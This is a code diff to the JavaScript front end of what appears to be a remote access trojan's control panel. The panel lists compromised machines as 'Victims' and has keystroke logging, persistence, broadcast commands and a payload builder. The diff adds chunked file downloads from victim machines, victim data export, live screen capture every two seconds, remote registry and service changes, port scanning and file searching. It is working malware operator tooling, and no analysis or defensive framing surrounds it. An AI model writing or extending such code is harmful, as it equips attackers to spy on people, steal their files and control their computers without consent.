@@ -6,7 +6,7 @@ const $$ = (s, r = document) => Array.from(r.querySelectorAll(s));
 const TITLES = {
   sessions: 'Victims', terminal: 'Terminal', files: 'Files', screen: 'Screen',
   keys: 'Keystrokes', processes: 'Processes', persist: 'Persistence', tools: 'Tools',
-  broadcast: 'Broadcast', builder: 'Builder', settings: 'Settings'
+  broadcast: 'Broadcast', activity: 'Activity', builder: 'Builder', settings: 'Settings'
 };
 
 let TOKEN = localStorage.getItem('wta_token') || '';
@@ -299,9 +299,18 @@ function addTag() {
 }
 $('#noteSave').addEventListener('click', () => saveMeta({ note: $('#iNote').value }));
 
+function exportVictim() {
+  if (!selected) return;
+  const a = document.createElement('a');
+  a.href = '/api/session/' + encodeURIComponent(selected) + '/export?token=' + encodeURIComponent(TOKEN);
+  a.download = selected + '.json';
+  a.click();
+}
+
 $$('#inspectorBody [data-act]').forEach((b) => b.addEventListener('click', () => {
   const act = b.dataset.act;
   if (act === 'remove') { removeVictim(); return; }
+  if (act === 'export') { exportVictim(); return; }
   go(act);
   if (act === 'files') filesList();
   if (act === 'screen') captureScreen();
@@ -442,18 +451,38 @@ $('#filesHome').addEventListener('click', () => {
 function downloadFile() {
   const p = $('#fileSrc').value.trim();
   if (!p) return toast('set a source path', 'err');
-  toast('downloading…', '');
-  busy($('#opDownload'), send('download', p).then((r) => {
-    if (!r) return;
-    if (!r.ok) return toast(r.data, 'err');
-    const bytes = Uint8Array.from(atob(r.data), (c) => c.charCodeAt(0));
-    const a = document.createElement('a');
-    a.href = URL.createObjectURL(new Blob([bytes]));
-    a.download = r.filename || 'download.bin';
-    a.click();
-    setTimeout(() => URL.revokeObjectURL(a.href), 4000);
-    toast('saved ' + a.download + ' · ' + bytes.length + ' B', 'ok');
-  }));
+  const progress = $('#dlProgress');
+  progress.classList.remove('hidden');
+  $('#dlBar').style.width = '0%';
+  $('#dlText').textContent = 'starting…';
+  busy($('#opDownload'), (async () => {
+    const chunk = 262144;
+    let offset = 0, total = 0, name = 'download.bin';
+    const parts = [];
+    while (true) {
+      const r = await send('download', p + '\x1f' + offset + '\x1f' + chunk);
+      if (!r) break;
+      if (!r.ok) { toast(r.data, 'err'); break; }
+      total = Number(r.total || total);
+      name = r.filename || name;
+      const bytes = r.data ? Uint8Array.from(atob(r.data), (c) => c.charCodeAt(0)) : new Uint8Array(0);
+      if (bytes.length) parts.push(bytes);
+      offset += Number(r.length != null ? r.length : bytes.length);
+      const pct = total ? Math.min(100, Math.round((offset / total) * 100)) : 0;
+      $('#dlBar').style.width = pct + '%';
+      $('#dlText').textContent = offset + ' / ' + (total || '?') + ' bytes · ' + pct + '%';
+      if (r.eof || offset >= total) break;
+    }
+    if (offset > 0) {
+      const a = document.createElement('a');
+      a.href = URL.createObjectURL(new Blob(parts));
+      a.download = name;
+      a.click();
+      setTimeout(() => URL.revokeObjectURL(a.href), 5000);
+      toast('saved ' + name + ' · ' + offset + ' B', 'ok');
+    }
+    setTimeout(() => progress.classList.add('hidden'), 1400);
+  })());
 }
 function fileOp(type, btn) {
   const src = $('#fileSrc').value.trim();
@@ -496,23 +525,49 @@ $('#clipSet').addEventListener('click', () => {
 });
 
 /* ---------- screen ---------- */
-function captureScreen() {
-  if (!selected) return toast('select a victim first', 'err');
-  const panel = $('.screen-panel');
-  const overlay = document.createElement('div');
-  overlay.className = 'screen-load';
-  overlay.innerHTML = '<span class="spinner"></span><span>capturing display</span>';
-  panel.appendChild(overlay);
-  busy($('#screenCapture'), send('screenshot', $('#screenMode').value).then((r) => {
-    overlay.remove();
-    if (!r) return;
-    if (!r.ok) return toast(r.data, 'err');
-    $('#screenImg').src = 'data:image/png;base64,' + r.data;
-    $('#screenImg').classList.remove('hidden');
-    $('#screenEmpty').classList.add('hidden');
-  }));
+let screenTimer = null;
+
+function applyScreen(r) {
+  if (!r || !r.ok) return;
+  $('#screenImg').src = 'data:image/png;base64,' + r.data;
+  $('#screenImg').classList.remove('hidden');
+  $('#screenEmpty').classList.add('hidden');
 }
-$('#screenCapture').addEventListener('click', captureScreen);
+
+function captureScreen(silent = false) {
+  if (!selected) { if (!silent) toast('select a victim first', 'err'); return; }
+  let overlay = null;
+  if (!silent) {
+    overlay = document.createElement('div');
+    overlay.className = 'screen-load';
+    overlay.innerHTML = '<span class="spinner"></span><span>capturing display</span>';
+    $('.screen-panel').appendChild(overlay);
+  }
+  const p = send('screenshot', $('#screenMode').value).then((r) => {
+    if (overlay) overlay.remove();
+    if (!r) return;
+    if (!r.ok) { if (!silent) toast(r.data, 'err'); return; }
+    applyScreen(r);
+  });
+  if (!silent) busy($('#screenCapture'), p);
+}
+
+function stopLive() {
+  if (screenTimer) { clearInterval(screenTimer); screenTimer = null; }
+  const btn = $('#screenLive');
+  if (btn) { btn.classList.remove('accent'); btn.textContent = 'Live'; }
+}
+
+function toggleLive() {
+  if (screenTimer) { stopLive(); return; }
+  const btn = $('#screenLive');
+  btn.classList.add('accent');
+  btn.textContent = 'Stop';
+  captureScreen(true);
+  screenTimer = setInterval(() => { if (selected) captureScreen(true); }, 2000);
+}
+$('#screenCapture').addEventListener('click', () => captureScreen(false));
+$('#screenLive').addEventListener('click', toggleLive);
 
 /* ---------- keys ---------- */
 $('#keysStart').addEventListener('click', () => busy($('#keysStart'), send('keylog', 'start').then((r) => { if (r) toast(r.data, r.ok ? 'ok' : 'err'); })));
@@ -555,6 +610,46 @@ $('#findForm').addEventListener('submit', (e) => {
   const pattern = $('#findPattern').value.trim() || '*';
   runTool('find', currentPath ? currentPath + '\x1f' + pattern : pattern, $('#findForm button'));
 });
+$('#regRun').addEventListener('click', () => {
+  const path = $('#regPath').value.trim();
+  if (!path) return toast('registry path required', 'err');
+  const arg = [$('#regAction').value, path, $('#regName').value.trim(), $('#regValue').value].join('\x1f');
+  runTool('reg', arg, $('#regRun'));
+});
+$('#svcRun').addEventListener('click', () => {
+  const name = $('#svcName').value.trim();
+  if (!name) return toast('service name required', 'err');
+  runTool('svc', $('#svcAction').value + '\x1f' + name, $('#svcRun'));
+});
+$('#scanRun').addEventListener('click', () => {
+  const host = $('#scanHost').value.trim() || '127.0.0.1';
+  const ports = $('#scanPorts').value.trim() || '80,443';
+  runTool('scan', host + '\x1f' + ports, $('#scanRun'));
+});
+$('#grepRun').addEventListener('click', () => {
+  const pattern = $('#grepPattern').value.trim();
+  if (!pattern) return toast('pattern required', 'err');
+  runTool('grep', pattern + '\x1f' + $('#grepPath').value.trim(), $('#grepRun'));
+});
+$('#previewRun').addEventListener('click', () => {
+  const path = $('#previewPath').value.trim();
+  if (!path) return toast('file path required', 'err');
+  runTool('preview', path, $('#previewRun'));
+});
+
+/* ---------- activity ---------- */
+function loadActivity() {
+  api('/api/activity?limit=200').then((d) => {
+    const events = (d.events || []).slice().reverse();
+    $('#activityBody').innerHTML = events.map((e) => {
+      const t = new Date((e.ts || 0) * 1000).toLocaleTimeString();
+      const detail = e.data ? JSON.stringify(e.data) : '';
+      return `<tr><td class="mono dim">${esc(t)}</td><td><span class="badge">${esc(e.event)}</span></td><td class="mono dim">${esc(detail.slice(0, 240))}</td></tr>`;
+    }).join('') || '<tr><td colspan="3" class="dim">no events</td></tr>';
+  }).catch(() => {});
+}
+$('#activityRefresh').addEventListener('click', loadActivity);
+$('#activityClear').addEventListener('click', () => { $('#activityBody').innerHTML = ''; });
 
 /* ---------- broadcast ---------- */
 function broadcast(cmd) {
@@ -614,6 +709,8 @@ function go(view) {
   $$('.nav').forEach((n) => n.classList.toggle('on', n.dataset.view === view));
   $$('.view').forEach((v) => v.classList.toggle('on', v.id === 'view-' + view));
   $('#crumb').textContent = TITLES[view] || view;
+  if (view !== 'screen') stopLive();
+  if (view === 'activity') loadActivity();
   if (view === 'builder') refreshBuilderUrl();
   if (view === 'settings') health();
 }
@@ -624,7 +721,7 @@ $$('[data-goto]').forEach((b) => b.addEventListener('click', () => go(b.dataset.
 const PALETTE_ACTIONS = [
   ['sessions', 'Victims'], ['terminal', 'Terminal'], ['files', 'Files'], ['screen', 'Screen'],
   ['keys', 'Keystrokes'], ['processes', 'Processes'], ['persist', 'Persistence'],
-  ['tools', 'Tools'], ['broadcast', 'Broadcast'], ['builder', 'Builder'], ['settings', 'Settings']
+  ['tools', 'Tools'], ['broadcast', 'Broadcast'], ['activity', 'Activity'], ['builder', 'Builder'], ['settings', 'Settings']
 ];
 function openPalette() {
   $('#palette').classList.remove('hidden');
